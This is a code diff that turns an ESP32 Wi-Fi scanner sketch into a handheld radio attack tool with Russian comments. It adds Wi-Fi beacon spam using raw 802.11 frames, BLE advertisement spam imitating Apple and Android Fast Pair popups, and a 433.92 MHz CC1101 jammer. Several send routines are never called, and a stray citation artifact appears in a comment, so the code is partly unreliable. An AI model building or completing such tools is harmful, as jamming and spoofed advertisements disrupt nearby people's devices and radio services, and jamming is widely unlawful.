@@ -1,329 +1,353 @@
-/**********************************************************************
- *  MARADER v3 :: Wi-Fi scanner -> ST7735S 0.96" 160x80, ESP32
- *  English only, ASCII fonts (no cyrillic)
- **********************************************************************/
-#include <WiFi.h>
 #include <TFT_eSPI.h>
-#include <U8g2_for_TFT_eSPI.h>
+#include <ESP32Encoder.h>
+#include <WiFi.h>
+#include <esp_wifi.h>
+#include <NimBLEDevice.h>
+#include <ELECHOUSE_CC1101_SRC_DRV.h>
 
-#define TITLE           "MARADER"
-#define FONT_LEVEL      1        // 0 = 6x12, 1 = 7x13, 2 = 9x15
-#define BTN_A           0        // BOOT
-#define BTN_B           32
-#define LONG_MS         700
-#define SCAN_PERIOD_MS  30000
-#define PASSIVE_SCAN    0        // 1 = passive only
-#define MERGE_SAME_SSID 1
-#define AUTO_SCROLL_MS  3000     // 0 = disable
-#define MAX_NETS        64
+// ================== НАСТРОЙКА ПИНОВ ==================
+#define TFT_CS   5
+#define TFT_DC   17
+#define TFT_RST  16
 
-#if FONT_LEVEL == 0
-  #define F_BIG u8g2_font_6x12_tf
-#elif FONT_LEVEL == 1
-  #define F_BIG u8g2_font_7x13_tf
-#else
-  #define F_BIG u8g2_font_9x15_tf
-#endif
-#define F_SMALL u8g2_font_6x12_tf
-#define F_TINY  u8g2_font_4x6_tf
+#define CC1101_SCK  14
+#define CC1101_MISO 27
+#define CC1101_MOSI 13
+#define CC1101_CSN  15
+#define CC1101_GDO0 4
+#define CC1101_GDO2 2
 
-// ---- all custom types declared before first function ----
-struct Net { String ssid, bssid; int8_t rssi; uint8_t ch; wifi_auth_mode_t auth; };
-struct Btn { uint8_t pin; bool prev; uint32_t tDown; bool longFired; };
-enum View { V_LIST, V_DETAIL, V_CH };
-enum Ev   { EV_NONE, EV_SHORT, EV_LONG };
+#define ENC_CLK 32
+#define ENC_DT  33
+#define ENC_SW  25
 
-TFT_eSPI tft;
-TFT_eSprite spr(&tft);
-U8g2_for_TFT_eSPI u8f;
+// ================== ГЛОБАЛЬНЫЕ ОБЪЕКТЫ ==================
+TFT_eSPI tft = TFT_eSPI();
+ESP32Encoder encoder;
 
-Net nets[MAX_NETS];
-uint8_t netCount = 0, cursor = 0, pages = 1;
-bool scanning = false, needDraw = true;
-uint32_t tScan = 0, tDraw = 0, tAuto = 0, tUser = 0;
-int ascBig, lineH, headH, listTop, rowsPerPage;
-View view = V_LIST;
-Btn bA{BTN_A, HIGH, 0, false}, bB{BTN_B, HIGH, 0, false};
+// ================== СОСТОЯНИЕ МЕНЮ ==================
+enum Screen { MAIN_MENU, RUNNING };
+Screen currentScreen = MAIN_MENU;
 
-// --------- helper: apply font + transparent mode + colors ------------
-static inline void applyFont(const uint8_t *font) {
-  u8f.setFont(font);
-  u8f.setFontMode(1);              // transparent mode — fixes white squares
-  u8f.setForegroundColor(TFT_WHITE);
-  u8f.setBackgroundColor(TFT_BLACK);
-}
+int menuIndex = 0;
+int runningIndex = -1;
+bool processRunning = false;
+long lastEncoderPos = 0;
 
-// ---------------- helpers ----------------
-const char* authName(wifi_auth_mode_t a) {
-  switch (a) {
-    case WIFI_AUTH_OPEN:            return "Open";
-    case WIFI_AUTH_WEP:             return "WEP";
-    case WIFI_AUTH_WPA_PSK:         return "WPA-PSK";
-    case WIFI_AUTH_WPA2_PSK:        return "WPA2-PSK";
-    case WIFI_AUTH_WPA_WPA2_PSK:    return "WPA/WPA2";
-    case WIFI_AUTH_WPA2_ENTERPRISE: return "WPA2-ENT";
-    case WIFI_AUTH_WPA3_PSK:        return "WPA3-PSK";
-    case WIFI_AUTH_WPA2_WPA3_PSK:   return "WPA2/WPA3";
-    default:                        return "Secured";
-  }
-}
+const char* mainMenuItems[] = {
+  "Wi-Fi Beacon Spam",
+  "Wi-Fi Scan",
+  "BLE Spam (iOS/Android)",
+  "CC1101 Scan",
+  "CC1101 Jammer"
+};
+const int MAIN_MENU_COUNT = sizeof(mainMenuItems) / sizeof(mainMenuItems[0]);
 
-int rssiLevel(int8_t r) {
-  if (r >= -55) return 4;
-  if (r >= -65) return 3;
-  if (r >= -75) return 2;
-  if (r >= -85) return 1;
-  return 0;
-}
+// ================== ПРОТОТИПЫ ==================
+void drawMenu();
+void drawRunning();
+void handleEncoder();
+void handleButton();
+void stopCurrentProcess();
 
-void drawClipped(int x, int y, const char* s, int maxW) {
-  char buf[80];
-  size_t n = strlen(s);
-  if (n > sizeof(buf) - 1) n = sizeof(buf) - 1;
-  memcpy(buf, s, n); buf[n] = 0;
-  // strip non-printable ASCII (keeps names readable)
-  for (size_t i = 0; i < n; i++) {
-    uint8_t c = (uint8_t)buf[i];
-    if (c < 0x20 || c > 0x7E) buf[i] = '?';
-  }
-  while (buf[0] && u8f.getUTF8Width(buf) > maxW) buf[strlen(buf) - 1] = 0;
-  u8f.drawUTF8(x, y, buf);
-}
+void startBeaconSpam();
+void stopBeaconSpam();
+void startWiFiScan();
+void stopWiFiScan();
+void startBLESpam();
+void stopBLESpam();
+void startCC1101Scan();
+void stopCC1101Scan();
+void startCC1101Jammer();
+void stopCC1101Jammer();
 
-void drawLock(int x, int y, bool open, uint16_t col) {
-  spr.fillRect(x, y + 3, 5, 3, col);
-  if (open) { spr.drawPixel(x + 4, y + 1, col); spr.drawPixel(x + 4, y + 2, col); }
-  else      { spr.drawRect(x + 1, y, 3, 4, col); }
-}
-
-void drawBars(int x, int baseY, int8_t r, uint16_t col) {
-  int lv = rssiLevel(r);
-  for (int i = 0; i < 4; i++) {
-    int h = 2 + i * 2, bx = x + i * 3;
-    if (i < lv) spr.fillRect(bx, baseY - h, 2, h, col);
-    else        spr.drawPixel(bx, baseY - 1, col);
-  }
-}
-
-void drawHeader(const char* title, const char* right) {
-  applyFont(F_BIG);
-  int base = ascBig + 1;
-  u8f.drawUTF8(2, base, title);
-  u8f.drawUTF8(158 - u8f.getUTF8Width(right), base, right);
-  for (int x = 0; x < 160; x += 2) spr.drawPixel(x, headH - 1, TFT_WHITE);
-}
-
-// ---------------- views ----------------
-void viewList() {
-  char right[16];
-  if (scanning) snprintf(right, sizeof right, "%s", (millis() / 500) % 2 ? "SCAN" : "");
-  else          snprintf(right, sizeof right, "%d", netCount);
-  drawHeader(TITLE, right);
-
-  uint8_t page = cursor / rowsPerPage;
-  if (pages > 1) { int seg = 160 / pages; spr.fillRect(page * seg, headH - 1, seg, 1, TFT_WHITE); }
-
-  applyFont(F_BIG);
-  if (netCount == 0) {
-    const char* m = scanning ? "Scanning..." : "No networks";
-    u8f.drawUTF8((160 - u8f.getUTF8Width(m)) / 2, 50, m);
-    return;
-  }
-  for (int i = 0; i < rowsPerPage; i++) {
-    int idx = page * rowsPerPage + i;
-    if (idx >= netCount) break;
-    int top = listTop + i * lineH;
-    bool sel = (idx == cursor);
-    uint16_t fg = TFT_WHITE;
-    if (sel) spr.fillRect(0, top - 1, 160, lineH, TFT_WHITE), fg = TFT_BLACK;
-    u8f.setForegroundColor(fg);
-
-    drawLock(2, top + (lineH - 6) / 2, nets[idx].auth == WIFI_AUTH_OPEN, fg);
-    const char* nm = nets[idx].ssid.length() ? nets[idx].ssid.c_str() : "<hidden>";
-    drawClipped(10, top + ascBig, nm, 134);
-    drawBars(147, top + lineH - 2, nets[idx].rssi, fg);
-  }
-}
-
-void viewDetail() {
-  if (!netCount) { viewList(); return; }
-  Net &n = nets[cursor];
-  char right[16];
-  snprintf(right, sizeof right, "%d/%d", cursor + 1, netCount);
-  drawHeader("NETWORK", right);
-
-  applyFont(F_BIG);
-  const char* nm = n.ssid.length() ? n.ssid.c_str() : "<hidden>";
-  int w = u8f.getUTF8Width(nm), y = listTop + ascBig;
-  if (w <= 156) u8f.drawUTF8(2, y, nm);
-  else {
-    int off = (millis() / 60) % (w + 30);
-    u8f.drawUTF8(2 - off, y, nm);
-    u8f.drawUTF8(2 - off + w + 30, y, nm);
-  }
-
-  applyFont(F_SMALL);
-  int ascS = u8f.getFontAscent(), lineS = ascS - u8f.getFontDescent() + 1;
-  int y2 = listTop + lineH + ascS + 1;
-  char buf[40];
-  snprintf(buf, sizeof buf, "CH %d    %d dBm", n.ch, n.rssi);
-  u8f.drawUTF8(2, y2, buf);
-  u8f.drawUTF8(2, y2 + lineS, authName(n.auth));
-  u8f.drawUTF8(2, y2 + 2 * lineS, n.bssid.c_str());
-
-  int lv = constrain(map(n.rssi, -95, -40, 0, 158), 0, 158);
-  spr.drawRect(0, 75, 160, 5, TFT_WHITE);
-  spr.fillRect(1, 76, lv, 3, TFT_WHITE);
-}
-
-void viewChannels() {
-  char right[16]; snprintf(right, sizeof right, "%d", netCount);
-  drawHeader("CHANNELS", right);
-
-  int cnt[15] = {0}, mx = 1;
-  for (int i = 0; i < netCount; i++) {
-    uint8_t c = nets[i].ch;
-    if (c >= 1 && c <= 14) { cnt[c]++; if (cnt[c] > mx) mx = cnt[c]; }
-  }
-  const int bottom = 68, bw = 160 / 14;
-  for (int c = 1; c <= 14; c++) {
-    int x = (c - 1) * bw + 1;
-    int h = cnt[c] * (bottom - listTop) / mx;
-    if (h) spr.fillRect(x, bottom - h, bw - 2, h, TFT_WHITE);
-    else   spr.drawPixel(x, bottom, TFT_WHITE);
-    applyFont(F_TINY);
-    char b[4]; snprintf(b, sizeof b, "%d", c);
-    u8f.drawUTF8(x + (bw - 2 - u8f.getUTF8Width(b)) / 2, 78, b);
-  }
-  spr.drawFastHLine(0, bottom + 1, 160, TFT_WHITE);
-}
-
-void render() {
-  spr.fillSprite(TFT_BLACK);
-  if      (view == V_DETAIL) viewDetail();
-  else if (view == V_CH)     viewChannels();
-  else                       viewList();
-  spr.pushSprite(0, 0);
-}
-
-// ---------------- scanning ----------------
-void startScan() {
-  WiFi.scanDelete();
-  scanning = (WiFi.scanNetworks(true, true, PASSIVE_SCAN, 250) == WIFI_SCAN_RUNNING);
-  tScan = millis(); needDraw = true;
-}
-
-void collect(int n) {
-  netCount = 0;
-  for (int i = 0; i < n; i++) {
-    String s = WiFi.SSID(i);
-    int8_t r = (int8_t)WiFi.RSSI(i);
-    int dup = -1;
-#if MERGE_SAME_SSID
-    if (s.length()) for (int j = 0; j < netCount; j++) if (nets[j].ssid == s) { dup = j; break; }
-#endif
-    if (dup >= 0) {
-      if (r > nets[dup].rssi) {
-        nets[dup].rssi = r; nets[dup].ch = WiFi.channel(i);
-        nets[dup].bssid = WiFi.BSSIDstr(i); nets[dup].auth = WiFi.encryptionType(i);
-      }
-      continue;
-    }
-    if (netCount >= MAX_NETS) break;
-    nets[netCount].ssid = s;
-    nets[netCount].bssid = WiFi.BSSIDstr(i);
-    nets[netCount].rssi = r;
-    nets[netCount].ch = WiFi.channel(i);
-    nets[netCount].auth = WiFi.encryptionType(i);
-    netCount++;
-  }
-  for (int i = 1; i < netCount; i++) {
-    Net key = nets[i]; int j = i - 1;
-    while (j >= 0 && nets[j].rssi < key.rssi) { nets[j + 1] = nets[j]; j--; }
-    nets[j + 1] = key;
-  }
-  pages = (netCount + rowsPerPage - 1) / rowsPerPage; if (!pages) pages = 1;
-  if (cursor >= netCount) cursor = 0;
-  WiFi.scanDelete();
-  needDraw = true;
-  Serial.printf("Found %d networks\n", netCount);
-}
-
-// ---------------- buttons ----------------
-Ev pollBtn(Btn &b) {
-  bool now = digitalRead(b.pin);
-  Ev e = EV_NONE;
-  if (b.prev == HIGH && now == LOW) { b.tDown = millis(); b.longFired = false; delay(5); }
-  if (now == LOW && !b.longFired && millis() - b.tDown > LONG_MS) { b.longFired = true; e = EV_LONG; }
-  if (b.prev == LOW && now == HIGH && !b.longFired && millis() - b.tDown > 30) e = EV_SHORT;
-  b.prev = now;
-  return e;
-}
-
-void handleUI(Ev ea, Ev eb) {
-  if (ea || eb) { tUser = millis(); needDraw = true; }
-  if (eb == EV_LONG) { startScan(); return; }
-  uint8_t n = netCount ? netCount : 1;
-  switch (view) {
-    case V_LIST:
-      if (ea == EV_SHORT) cursor = (cursor + 1) % n;
-      if (ea == EV_LONG && netCount) view = V_DETAIL;
-      if (eb == EV_SHORT) view = V_CH;
-      break;
-    case V_DETAIL:
-      if (ea == EV_SHORT) cursor = (cursor + 1) % n;
-      if (ea == EV_LONG || eb == EV_SHORT) view = V_LIST;
-      break;
-    case V_CH:
-      if (ea != EV_NONE || eb == EV_SHORT) view = V_LIST;
-      break;
-  }
-}
-
+// ================== НАСТРОЙКА ==================
 void setup() {
   Serial.begin(115200);
-  pinMode(BTN_A, INPUT_PULLUP);
-  pinMode(BTN_B, INPUT_PULLUP);
+  delay(1000);
 
   tft.init();
-  tft.setRotation(3);
+  // ИСПРАВЛЕНИЕ: поворот экрана. Если всё ещё перевёрнут, попробуйте 1 или 4.
+  tft.setRotation(3); 
   tft.fillScreen(TFT_BLACK);
-  spr.createSprite(160, 80);
-  u8f.begin(spr);
 
-  applyFont(F_BIG);                 // set font + transparent mode + colors
-  ascBig = u8f.getFontAscent();
-  lineH  = ascBig - u8f.getFontDescent() + 1;
-  headH  = ascBig - u8f.getFontDescent() + 3;
-  listTop = headH + 1;
-  rowsPerPage = (80 - listTop) / lineH;
-  if (rowsPerPage < 1) rowsPerPage = 1;
-  Serial.printf("Font line: %d px, rows on screen: %d\n", lineH, rowsPerPage);
+  // Настройка энкодера
+  ESP32Encoder::useInternalWeakPullResistors = puType::up;
+  encoder.attachHalfQuad(ENC_DT, ENC_CLK); // Полушаговый режим
+  encoder.setFilter(1023); // Максимальный аппаратный антидребезг[reference:1]
+  encoder.setCount(0);
+  pinMode(ENC_SW, INPUT_PULLUP);
 
-  WiFi.mode(WIFI_STA);
-  WiFi.disconnect(true);
-  WiFi.setTxPower(WIFI_POWER_8_5dBm);
-  delay(100);
+  // Инициализация CC1101
+  ELECHOUSE_cc1101.Init();
+  if (ELECHOUSE_cc1101.getCC1101()) {
+    Serial.println("CC1101 OK");
+  } else {
+    Serial.println("CC1101 NOT FOUND");
+  }
 
-  render();
-  startScan();
+  drawMenu();
 }
 
+// ================== ОСНОВНОЙ ЦИКЛ ==================
 void loop() {
-  handleUI(pollBtn(bA), pollBtn(bB));
+  handleEncoder();
+  handleButton();
+}
 
-  if (scanning) {
-    int n = WiFi.scanComplete();
-    if (n >= 0) { collect(n); scanning = false; }
-    else if (n == WIFI_SCAN_FAILED) { scanning = false; tScan = millis(); needDraw = true; }
+// ================== ЭНКОДЕР (1 щелчок = 1 шаг) ==================
+void handleEncoder() {
+  // Делитель 2 компенсирует полушаги, чтобы 1 физический щелчок = 1 сдвиг меню
+  long newPos = encoder.getCount() / 2;
+  if (newPos != lastEncoderPos) {
+    int delta = newPos - lastEncoderPos;
+    lastEncoderPos = newPos;
+
+    if (currentScreen == MAIN_MENU) {
+      menuIndex = (menuIndex + delta + MAIN_MENU_COUNT) % MAIN_MENU_COUNT;
+      drawMenu();
+    }
   }
-  if (!scanning && millis() - tScan > SCAN_PERIOD_MS) startScan();
+}
 
-  if (AUTO_SCROLL_MS && view == V_LIST && netCount > rowsPerPage &&
-      millis() - tUser > 8000 && millis() - tAuto > AUTO_SCROLL_MS) {
-    cursor = (cursor + 1) % netCount; tAuto = millis(); needDraw = true;
+// ================== КНОПКА ==================
+void handleButton() {
+  static bool lastState = HIGH;
+  bool state = digitalRead(ENC_SW);
+
+  if (lastState == HIGH && state == LOW) { // Нажатие
+    delay(50);
+    if (digitalRead(ENC_SW) == LOW) {
+      if (currentScreen == MAIN_MENU) {
+        runningIndex = menuIndex;
+        currentScreen = RUNNING;
+        processRunning = true;
+
+        switch (runningIndex) {
+          case 0: startBeaconSpam(); break;
+          case 1: startWiFiScan(); break;
+          case 2: startBLESpam(); break;
+          case 3: startCC1101Scan(); break;
+          case 4: startCC1101Jammer(); break;
+        }
+        drawRunning();
+      } else if (currentScreen == RUNNING) {
+        stopCurrentProcess();
+        processRunning = false;
+        runningIndex = -1;
+        currentScreen = MAIN_MENU;
+        drawMenu();
+      }
+    }
+    lastState = LOW;
+  } else if (lastState == LOW && state == HIGH) {
+    lastState = HIGH;
+  }
+}
+
+// ================== ОСТАНОВКА ==================
+void stopCurrentProcess() {
+  if (runningIndex < 0) return;
+  switch (runningIndex) {
+    case 0: stopBeaconSpam(); break;
+    case 1: stopWiFiScan(); break;
+    case 2: stopBLESpam(); break;
+    case 3: stopCC1101Scan(); break;
+    case 4: stopCC1101Jammer(); break;
+  }
+}
+
+// ================== ОТРИСОВКА ==================
+void drawMenu() {
+  tft.fillScreen(TFT_BLACK);
+  tft.setTextSize(1);
+  tft.setTextColor(TFT_WHITE, TFT_BLACK);
+
+  const int visibleItems = 5;
+  int startIdx = 0;
+  if (menuIndex >= visibleItems) {
+    startIdx = menuIndex - visibleItems + 1;
   }
 
-  bool tick = (scanning && millis() - tDraw > 400) || (view == V_DETAIL && millis() - tDraw > 60);
-  if (needDraw || tick) { render(); needDraw = false; tDraw = millis(); }
+  for (int i = 0; i < visibleItems && (startIdx + i) < MAIN_MENU_COUNT; i++) {
+    int idx = startIdx + i;
+    int y = i * 16;
+    if (idx == menuIndex) {
+      tft.fillRect(0, y, 160, 16, TFT_BLUE);
+      tft.setTextColor(TFT_WHITE, TFT_BLUE);
+    } else {
+      tft.setTextColor(TFT_WHITE, TFT_BLACK);
+    }
+    tft.setCursor(4, y + 2);
+    tft.println(mainMenuItems[idx]);
+  }
+}
+
+void drawRunning() {
+  tft.fillScreen(TFT_BLACK);
+  tft.setTextColor(TFT_GREEN, TFT_BLACK);
+  tft.setCursor(4, 4);
+  tft.println("RUNNING:");
+  tft.setCursor(4, 24);
+  tft.println(mainMenuItems[runningIndex]);
+  tft.setCursor(4, 48);
+  tft.setTextColor(TFT_YELLOW, TFT_BLACK);
+  tft.println("Press to STOP");
+}
+
+// ================== РЕАЛИЗАЦИЯ ФУНКЦИЙ ==================
+
+// ---------- Wi-Fi Beacon Spam ----------
+// Шаблон beacon-фрейма (109 байт). SSID рандомизируется.
+uint8_t beaconPacket[109] = {
+  0x80, 0x00, 0x00, 0x00, // Frame Control, Duration
+  0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF, // Dest MAC (broadcast)
+  0x01, 0x02, 0x03, 0x04, 0x05, 0x06, // Source MAC
+  0x01, 0x02, 0x03, 0x04, 0x05, 0x06, // BSSID
+  0x00, 0x00, // Sequence
+  // Fixed parameters (12 bytes)
+  0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+  // SSID (tag 0), длина и данные будут подставлены
+  0x00, 0x00,
+  // Supported rates (tag 1)
+  0x01, 0x04, 0x82, 0x84, 0x8B, 0x96,
+  // DS Parameter set (tag 3)
+  0x03, 0x01, 0x06
+};
+
+void startBeaconSpam() {
+  WiFi.mode(WIFI_STA);
+  WiFi.disconnect();
+  esp_wifi_set_channel(1, WIFI_SECOND_CHAN_NONE); // Фиксируем канал
+  Serial.println("Beacon Spam Started");
+}
+
+void stopBeaconSpam() {
+  // Всё останавливается при переключении режима Wi-Fi
+  WiFi.disconnect(true);
+  WiFi.mode(WIFI_OFF);
+  Serial.println("Beacon Spam Stopped");
+}
+
+// Генерация и отправка пачки beacon-фреймов (вызывается в цикле, если нужно)
+void sendBeaconBurst() {
+  for (int i = 0; i < 50; i++) {
+    // Рандомизируем SSID (длина 5-10 символов)
+    uint8_t ssidLen = random(5, 11);
+    beaconPacket[37] = ssidLen; // Tag length
+    for (int j = 0; j < ssidLen; j++) {
+      beaconPacket[38 + j] = random(0x20, 0x7F); // Печатные ASCII
+    }
+    // Отправляем
+    esp_wifi_80211_tx(WIFI_IF_STA, beaconPacket, 38 + ssidLen, false);
+    delay(1); // Небольшая пауза, чтобы не перегружать Wi-Fi стек
+  }
+}
+
+// ---------- Wi-Fi Scan ----------
+void startWiFiScan() {
+  WiFi.mode(WIFI_STA);
+  WiFi.disconnect();
+  Serial.println("Scanning...");
+  int n = WiFi.scanNetworks();
+  Serial.printf("Found %d networks\n", n);
+  for (int i = 0; i < n; i++) {
+    Serial.printf("%d: %s (%d dBm)\n", i + 1, WiFi.SSID(i).c_str(), WiFi.RSSI(i));
+  }
+  WiFi.scanDelete();
+}
+
+void stopWiFiScan() {
+  WiFi.scanDelete();
+  WiFi.mode(WIFI_OFF);
+}
+
+// ---------- BLE Spam ----------
+NimBLEServer* pServer = nullptr;
+NimBLEAdvertising* pAdvertising = nullptr;
+bool bleActive = false;
+
+// Полезная нагрузка для имитации Apple-устройств (упрощённо)
+uint8_t applePayload[] = {
+  0x1e, 0xff, 0x4c, 0x00, 0x07, 0x19, 0x07, 0x0e, 0x20, 0x00, 0x00, 0x00,
+  0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+  0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00
+};
+// Полезная нагрузка для Android (Fast Pair)
+uint8_t androidPayload[] = {
+  0x03, 0x03, 0x2d, 0xfe, // UUID Fast Pair
+  0x00, 0x00 // Дополнительные данные могут быть добавлены
+};
+
+void startBLESpam() {
+  NimBLEDevice::init("ESP_SPAM");
+  pServer = NimBLEDevice::createServer();
+  pAdvertising = NimBLEDevice::getAdvertising();
+
+  // Настраиваем параметры рекламы для максимальной заметности
+  pAdvertising->setMinInterval(0x20); // 32 * 0.625ms = 20ms
+  pAdvertising->setMaxInterval(0x20);
+
+  bleActive = true;
+  Serial.println("BLE Spam Started");
+}
+
+void stopBLESpam() {
+  bleActive = false;
+  if (pAdvertising) {
+    pAdvertising->stop();
+    pAdvertising = nullptr;
+  }
+  if (pServer) {
+    NimBLEDevice::deinit(true);
+    pServer = nullptr;
+  }
+  Serial.println("BLE Spam Stopped");
+}
+
+// Отправка рекламных пакетов (вызывается в цикле, если нужно)
+void sendBLEPacket() {
+  if (!bleActive || !pAdvertising) return;
+
+  static bool useApple = true;
+  NimBLEAdvertisementData advData;
+
+  if (useApple) {
+    // Исправление: используем addData вместо setPayload
+    advData.addData(applePayload, sizeof(applePayload));
+  } else {
+    // Для Android также можно использовать сырые данные
+    advData.addData(androidPayload, sizeof(androidPayload));
+    // Если хотите, чтобы отображалось имя, можно добавить его отдельно,
+    // но для спама лучше просто сырые байты.
+    // advData.setName("Android Device"); 
+  }
+  useApple = !useApple;
+
+  pAdvertising->setAdvertisementData(advData);
+  pAdvertising->start();
+  delay(50); // Пауза между пакетами
+  pAdvertising->stop();
+}
+
+// ---------- CC1101 Scan ----------
+void startCC1101Scan() {
+  ELECHOUSE_cc1101.setMHZ(433.92);
+  ELECHOUSE_cc1101.SetRx();
+  Serial.println("CC1101 Scan Started");
+}
+
+void stopCC1101Scan() {
+  ELECHOUSE_cc1101.setSidle();
+}
+
+// ---------- CC1101 Jammer ----------
+void startCC1101Jammer() {
+  ELECHOUSE_cc1101.setMHZ(433.92);
+  ELECHOUSE_cc1101.SetTx();
+  Serial.println("Jammer Started");
+}
+
+void stopCC1101Jammer() {
+  ELECHOUSE_cc1101.setSidle();
 }
